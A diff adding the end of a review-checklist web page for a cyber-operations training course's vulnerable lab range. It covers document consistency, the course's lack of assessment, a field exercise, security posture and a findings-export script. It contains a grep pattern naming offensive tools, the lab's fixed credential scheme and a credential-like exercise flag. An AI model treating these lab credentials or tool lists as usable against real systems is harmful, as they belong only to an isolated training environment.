+{
+k:"review", t:"E5A · Cross-document consistency",
+m:"Read the documents side by side and hunt for divergence. This is where a package rots first.",
+items:[
+      {s:"Confirm the six objectives, their order, their flag numbers and their names are identical in the README, Course Overview, Instructor Workbook §6/§8 and Student Workbook.", e:"One canonical set of six objective names, used everywhere."},
+      {s:"Confirm the tool list is identical across the README console-box description, the <b>Tools</b> block of every lab lesson in Course Overview §3, Instructor Workbook §14, and what is actually installed (you checked this in T3).", c:"grep -rIn -iE 'gobuster|ffuf|\\bjohn\\b|metasploit|msfconsole|burp' README.md docs/*.html docs/media/ range/", e:"One content-discovery tool name (<code>dirsearch</code>) used everywhere, and <b>zero hits</b> from that grep. None of those tools is installed on the console box, and nothing in the package should name one. This checklist lives in <code>docs/</code> and names those tools by design, so it matches itself: discount its own three hits. Any hit elsewhere is a finding: a tool named in a lesson, a command block, a hint or on a slide is a <b>Blocker</b>, because a student following it runs a command that does not exist. Check the decks yourself as well. A document-only check will not find it.", r:"README &quot;Architecture&quot; · docs/Course Overview.html §1.6 · docs/Instructor Workbook.html §14"},
+      {s:"Confirm the port and hostname conventions (80, 8080, 2201+, <code>target</code> vs <code>localhost</code>) are consistent in every document and every slide, and that anything hardcoding 80/8080 is instructor-side rather than a promise to the student.", e:"The published ports are configurable in <code>range/range.conf</code>, and both the launcher and the readiness probe read them from there. Confirm the documents describe that behavior, and that no student-facing text hardcodes 80/8080 as a promise. Instructor-side commands may use <code>localhost</code> and fixed ports, but they must be explicitly marked as run-from-host, as Instructor Workbook §4 and §9 do."},
+      {s:"Confirm the flag format and the flag summary table (Instructor Workbook §8) match what the range actually emitted for all six objectives on both profiles.", r:"docs/Instructor Workbook.html §8"},
+      {s:"Confirm the three course documents are genuinely self-contained and render everything they claim. They are the delivered form: there is no other copy, so anything broken here is broken for every reader.", c:"ls -l docs/*.html docs/media/\ngrep -c 'July 2026' docs/*.html\ngrep -o 'src=&quot;http\\|href=&quot;http\\|&lt;link' docs/*.html | sort | uniq -c\n# then open each one in a browser, offline, and print one to PDF", e:"Each file opens standalone with fonts, stylesheet and both SVG figures embedded, and <b>zero</b> external references. All three return a hit for the July 2026 issue date and carry the same version block (<b>CWOBC &middot; v1.1 &middot; July 2026</b>). Both diagrams from <code>docs/media/</code> render inline rather than as broken images, and the page prints without losing tables or code blocks. Confirm the internal table-of-contents links jump correctly. A missing figure or a broken link is a <b>Major</b> finding: these files are what an instructor opens at a field site with no network.", r:"README &quot;Course documents&quot;"},
+]
+},
+{
+k:"review", t:"E5B · The no-assessment posture",
+m:"The course specifies no assessment scheme. Confirm the absence is complete and nothing has drifted back into being a test.",
+items:[
+      {s:"This course specifies no assessment scheme: no rubric, no scoring, no pass mark, no graduation standard, no quiz, no morning check, no record sheet, no sign-off. That is deliberate; how operators are judged is the unit's business. <b>Do not raise its absence as a finding.</b> What you are checking is that the absence is complete, and that nothing has drifted into being a test.", c:"grep -rIn -iE 'rubric|pass mark|GO/NO-GO|points total|scoring sheet|\\bgraded\\b|\\bassess(ment|ed)\\b|[0-9]+/100' README.md setup.sh range/ docs/*.html docs/media/\n# decks, body and notes:\npython3 - <<'EOF'\nimport glob\nfrom pptx import Presentation\nfor f in sorted(glob.glob('slides/*.pptx')):\n    for n,s in enumerate(Presentation(f).slides,1):\n        t=' '.join(sh.text_frame.text for sh in s.shapes if sh.has_text_frame)\n        if s.has_notes_slide: t+=' '+s.notes_slide.notes_text_frame.text\n        for w in ('graded','rubric','pass mark','assessment'):\n            if w in t.lower(): print(f,n,w)\nEOF", e:"Two hits are legitimate and expected: &quot;Overall <b>assessment</b> and recommendation&quot; (a heading inside the operator-report template, Student Workbook), and &quot;<b>assessed</b> as Chinese state-sponsored&quot; (POI lesson 4.1). Everything else is a <b>Major</b> finding. The dangerous artifact is the one that tells an instructor to compute something. Do not grep <code>docs/</code> as a directory: this checklist lives there and contains every banned word by design.", r:"README.md · docs/*.html · slides/"},
+      {s:"Check the two things required of every student, and confirm neither is a test. <b>(1)</b> The Day-1 gate: no console credentials until the law and ROE block is done and the acknowledgment signed. That is an authorization control, not an examination. Instructor Workbook §3 puts its seven questions under &quot;Talk these through before the signature&quot; and directs them at the room, not at individuals. <b>(2)</b> The operator report: a written deliverable due end of Day 4, read and discussed, carrying no mark.", e:"Every document describes both events the same way. A gate question presented as something a student must pass, a knowledge check with a pass requirement attached, or a report described as marked, is a <b>Major</b> finding. Each turns a required event into an assessment the course does not have.", r:"docs/Course Overview.html §1.4 · docs/Instructor Workbook.html §3 and §11.3 · docs/Student Workbook.html"},
+]
+},
+{
+k:"review", t:"E5C · The field exercise",
+m:"Everything that surrounds the range on Day 5.",
+items:[
+      {s:"Review Course Overview §5 in full: 5.1 concept, 5.2 scenario, 5.3 what Sensitive Site Exploitation means here, 5.4 conduct, 5.5 injects, 5.6 timeline, 5.7 debrief (AAR).", e:"§5.4 must state buddy teams of two, the 3 h 30 m capture window, the same range as class, the LFX framing with the Operation BLACKVAULT mission card, and &quot;No opposing force&quot; (all five). §5.5 must mark the simulated casualty <b>mandatory</b>, state that injects are not briefed to students in advance, and leave which operator is taken out of the fight to the instructor on the day. §5.6's timeline must reconcile: a 0930–1300 capture inside an 0900–1330 on-site block, 4 h 30 m in total. §5.7 must be four debrief questions plus the per-objective defensive-control question, with a team turn-in of the flags captured, a short log and the casualty account. Nothing more. If any weight, percentage, total, team mark, pass threshold or verdict appears in §5, in the AAR or on the mission card, that is a <b>Major</b> finding.", r:"docs/Course Overview.html §5"},
+      {s:"Review Annex C Field Exercise Rules and the safety provisions. Confirm ENDEX authority, the &quot;stop for any real injury&quot; rule, and the rule that simulation injects begin and end only on an instructor's signal. Anything not signaled is real. Check that the annex leaves the staging of injects, and the safety limits around them, to the qualified field instructors rather than prescribing them.", e:"A first-time instructor could run this safely from the text alone."},
+      {s:"Confirm the Day-5 logistics in POI §6.3 are complete and obtainable: venue, LFX host built and verified before travel, mission cards, team laptops, timer, casualty prop, a closed network with no uplink, power for the full 4 h 30 m block, and a pre-built hot spare. Check the instructor ratio separately: §6.2 gives one instructor per 8–10 students for the labs, and §6.3 gives no ratio for the field exercise at all.", e:"Every item is something an instructor could actually obtain and check off. Say whether the absent Day-5 instructor ratio matters, given the injects and the safety load.", r:"docs/Course Overview.html §6.2 and §6.3"},
+      {s:"Rehearse the casualty inject: mid-objective, stop, hand your notes to a second person and have them continue from your written record alone.", e:"Tests the real claim behind the inject: that the capture sheets are good enough for a cold handover. If they are not, the inject stops testing handover and starts testing luck. POI §5.5 makes the simulated casualty the one <b>mandatory</b> inject and deliberately does not say which operator it takes out, and §5.7 requires each team to turn in a one-paragraph account of how they handled it; confirm the capture sheets can actually support both.", r:"docs/Course Overview.html §5.5 and §5.7 · docs/Student Workbook.html (capture sheets)"},
+]
+},
+{
+k:"review", t:"E5D · Security posture",
+m:"The three settled decisions, audited on their handling rather than re-litigated.",
+items:[
+      {s:"Security posture: credentials. Every console box uses the username <code>student</code>, and box N's password is <code>studentN</code>; the table is printed at every launch. That is a <b>settled decision</b> (Instructor Workbook §10) and is not open for re-litigation here: the range is a closed, deliberately-vulnerable lab and the isolation is the control, not the password. Audit the control that is actually load-bearing (that the range and its console boxes are unreachable from anything but the lab network) rather than the password policy.", e:"Judge whether the isolation is verifiable by an instructor in the classroom and at a field site. If it is not, that is the finding, and it is a <b>Major</b> one.", r:"docs/Instructor Workbook.html §10 and §13"},
+      {s:"Security posture: secrets in the package. Confirm the handling of <code>range/range.conf</code> (real lab passwords and flag values shipped, deliberately) is acceptable for how this package is actually distributed, and check nothing beyond throwaway lab values is present.", c:"cat range/range.conf\ncat .gitignore\nls -l range/range.conf range/.otr_profile 2>/dev/null", e:"<code>range/range.conf</code> holds throwaway lab values only (the root DB password, the two port variables and the six training flags), and <code>.gitignore</code> carries the recorded rationale for shipping it deliberately, alongside the rule that <code>range/.otr_profile</code> never is. Judge whether that is acceptable for how this package reaches instructors. There is no <code>.git</code> here, so there is no history to audit; say so in your report rather than treating it as clean.", r:"range/range.conf · .gitignore · README &quot;Security and handling&quot;"},
+      {s:"Security posture: exposure. Confirm published ports bind as intended and that the package gives an instructor a concrete way to verify isolation, not just an instruction to be isolated.", e:"Recommend a specific pre-class isolation check if none exists."},
+      {s:"Confirm nothing in the package invites students to attack anything outside the range, and that the ROE acknowledgment, Annex B, Annex C, the Day-1 gate and the mission card all say the same thing.", e:"One consistent, unambiguous scope statement across every document."},
+      {s:"Note the LFX flag content, then check the handling controls around it rather than the content decision itself. <code>OPER-CRED//svc_admin:Pyongyang2026</code> and the launch-code string name a real state actor and simulate nuclear release authority. <b>This framing is a deliberate, settled decision of the Course Director</b>. Realistic adversary framing is the point of the live-fire profile. Do not re-litigate it. What you are checking is that the handling holds: that the LFX strings are treated as exercise material, that the ROE and Annex C cover screenshots and photography at the field site, and that nothing invites a recovered string off the exercise network.", e:"Record whether the handling controls are adequate. If you believe the content decision itself should be revisited, raise it once to the Course Director as a separate recommendation, not as a finding. It has been considered and settled."},
+]
+},
+{
+k:"admin", t:"E5E · Consolidate and out-brief",
+m:"Turn the ticks into a decision the Course Director can act on.",
+items:[
+      {s:"Export the findings log from this checklist and reconcile it against your own notes.", e:"Press <b>Export findings</b> in the toolbar above."},
+      {s:"Assign a final severity to every finding and sort: Blockers first, then Major, then Minor."},
+      {s:"For each Blocker and Major, write a specific recommended remedy: the document, section and wording to change, or the range fix required. Findings without remedies are not actionable."},
+      {s:"Write the headline verdict in three sentences: does the range operate as documented; are the course documents fit to deliver as written; and what must be fixed before the next class."},
+      {s:"State your coverage and its limits: which architecture you tested on, which profile(s), how many console boxes, what you could not verify, and what a second reviewer should cover.", e:"Honest scoping protects both you and the Course Director."},
+      {s:"Confirm every claim in your report traces to a step in this checklist, so any finding can be reproduced by the range owner."},
+      {s:"Out-brief the Course Director. Walk the Blockers first, then the Majors, then the scope-of-claim judgement from E1D, then agree remediation owners and dates and hand over the findings log.", e:"Bring evidence, not just conclusions: for each Blocker, the exact command and the exact output. If you believe the settled decisions (the LFX flag content, the fixed console credentials, the absence of any assessment scheme) should be revisited, raise each once here as a separate recommendation rather than as a finding."},
+      {s:"Handle your material per the engagement terms: destroy or return your copy of the repo, flags, screenshots and notes as required, and confirm in writing.", e:"Do not retain flag values or lab credentials after the engagement closes."},
+]
+}
+]
+}
+];
+
+/* ============================ RENDER ============================ */
+const KLABEL = {review:"Editorial", range:"Technical", admin:"Admin"};
+const PLABEL = {};
+DATA.forEach(d=> PLABEL[d.n] = d.label || ("Day "+d.n));
+let counter = 0;
+
+function esc(s){return s;}
+
+function renderItem(dayN, item){
+  counter++;
+  const id = "i"+counter;
+  const el = document.createElement("div");
+  el.className = "item";
+  el.dataset.day = dayN;
+  el.dataset.id = id;
+  el.innerHTML =
+    '<input type="checkbox" class="cb" id="'+id+'">'+
+    '<div class="body-col">'+
+      '<p class="txt"><span class="id">'+id.replace("i","#")+'</span>'+item.s+'</p>'+
+      (item.c ? '<div class="cmd">'+item.c.replace(/</g,"&lt;").replace(/>/g,"&gt;")+'</div>' : '')+
+      (item.e ? '<p class="expect"><b>Expected:</b> '+item.e+'</p>' : '')+
+      (item.r ? '<p class="ref">↳ '+item.r+'</p>' : '')+
+      '<div class="finding">'+
+        '<select><option>Minor</option><option selected>Major</option><option>Blocker</option><option>Observation</option></select>'+
+        '<textarea placeholder="Finding: what failed / what is unclear / recommended remedy"></textarea>'+
+      '</div>'+
+    '</div>'+
+    '<button class="flagbtn" title="Flag a finding on this step">⚑</button>';
+  el.querySelector(".cb").addEventListener("change", e=>{
+    el.classList.toggle("done", e.target.checked); updateProgress();
+  });
+  el.querySelector(".flagbtn").addEventListener("click", ()=>{
+    el.classList.toggle("flagged");
+    if(el.classList.contains("flagged")) el.querySelector("textarea").focus();
+  });
+  return el;
+}
+
+function build(){
+  const root = document.getElementById("days");
+  DATA.forEach(day=>{
+    const d = document.createElement("section");
+    d.className = "day"; d.dataset.day = day.n;
+    const head = document.createElement("div");
+    head.className = "head";
+    head.innerHTML =
+      '<span class="daynum">'+(day.label || ("Day "+day.n))+'</span>'+
+      '<div><h2>'+day.title+'</h2><p class="meta">'+day.theme+' &nbsp;·&nbsp; '+day.meta+'</p></div>'+
+      '<div class="daystat"><div class="n" data-daystat="'+day.n+'">0 / 0</div><div class="t">complete</div></div>'+
+      '<span class="chev">▼</span>';
+    head.addEventListener("click", ()=> d.classList.toggle("collapsed"));
+    d.appendChild(head);
+    const body = document.createElement("div");
+    body.className = "body";
+    day.sections.forEach(sec=>{
+      const s = document.createElement("div");
+      s.className = "sect "+sec.k;
+      s.innerHTML = '<h3>'+sec.t+' &nbsp;<span style="opacity:.5;font-size:10px">['+KLABEL[sec.k]+']</span></h3>'+
+                    '<p class="smeta">'+sec.m+'</p>';
+      sec.items.forEach(it=> s.appendChild(renderItem(day.n, it)));
+      body.appendChild(s);
+    });
+    d.appendChild(body);
+    root.appendChild(d);
+  });
+  updateProgress();
+}
+
+function updateProgress(){
+  const all = document.querySelectorAll(".item");
+  const done = document.querySelectorAll(".item.done");
+  const pct = all.length ? Math.round(done.length/all.length*100) : 0;
+  document.getElementById("pct").textContent = done.length+" / "+all.length+"  ("+pct+"%)";
+  document.getElementById("fill").style.width = pct+"%";
+  DATA.forEach(day=>{
+    const a = document.querySelectorAll('.item[data-day="'+day.n+'"]').length;
+    const b = document.querySelectorAll('.item.done[data-day="'+day.n+'"]').length;
+    const el = document.querySelector('[data-daystat="'+day.n+'"]');
+    if(el) el.textContent = b+" / "+a;
+  });
+}
+
+function expandAll(open){
+  document.querySelectorAll(".day").forEach(d=> d.classList.toggle("collapsed", !open));
+}
+
+function exportFindings(){
+  const meta = {};
+  document.querySelectorAll(".meta-in").forEach(i=> meta[i.dataset.k] = i.value || "(not recorded)");
+  let md = "# CWOBC Third-Party Review: Findings Log\n\n";
+  Object.keys(meta).forEach(k=> md += "- **"+k+":** "+meta[k]+"\n");
+  const all = document.querySelectorAll(".item").length;
+  const done = document.querySelectorAll(".item.done").length;
+  md += "- **Steps completed:** "+done+" / "+all+"\n\n---\n\n";
+
+  const flagged = document.querySelectorAll(".item.flagged");
+  md += "## Findings ("+flagged.length+")\n\n";
+  if(!flagged.length) md += "_No findings raised._\n\n";
+  const order = {Blocker:0, Major:1, Minor:2, Observation:3};
+  const rows = [];
+  flagged.forEach(el=>{
+    rows.push({
+      sev: el.querySelector("select").value,
+      day: el.dataset.day,
+      step: el.querySelector(".txt").textContent.replace(/^#\d+\s*/,""),
+      note: el.querySelector("textarea").value.trim() || "(no note recorded)",
+      done: el.classList.contains("done")
+    });
+  });
+  rows.sort((a,b)=> order[a.sev]-order[b.sev] || a.day-b.day);
+  rows.forEach((r,i)=>{
+    md += "### "+(i+1)+". ["+r.sev.toUpperCase()+"] "+(PLABEL[r.day]||("Day "+r.day))+"\n\n";
+    md += "**Step:** "+r.step+"\n\n";
+    md += "**Finding:** "+r.note+"\n\n";
+  });
+
+  md += "---\n\n## Completed steps by part\n\n";
+  DATA.forEach(day=>{
+    const a = document.querySelectorAll('.item[data-day="'+day.n+'"]').length;
+    const b = document.querySelectorAll('.item.done[data-day="'+day.n+'"]').length;
+    md += "- **"+(day.label || ("Day "+day.n))+" · "+day.title+":** "+b+" / "+a+" complete\n";
+  });
+  md += "\n_Generated from the CWOBC Third-Party Review Checklist. Proprietary. © Deep Eyes, LLC._\n";
+
+  const blob = new Blob([md], {type:"text/markdown"});
+  const a = document.createElement("a");
+  a.href = URL.createObjectURL(blob);
+  a.download = "CWOBC-Review-Findings.md";
+  a.click();
+  URL.revokeObjectURL(a.href);
+}
+
+build();
+</script>
+</body>
+</html>
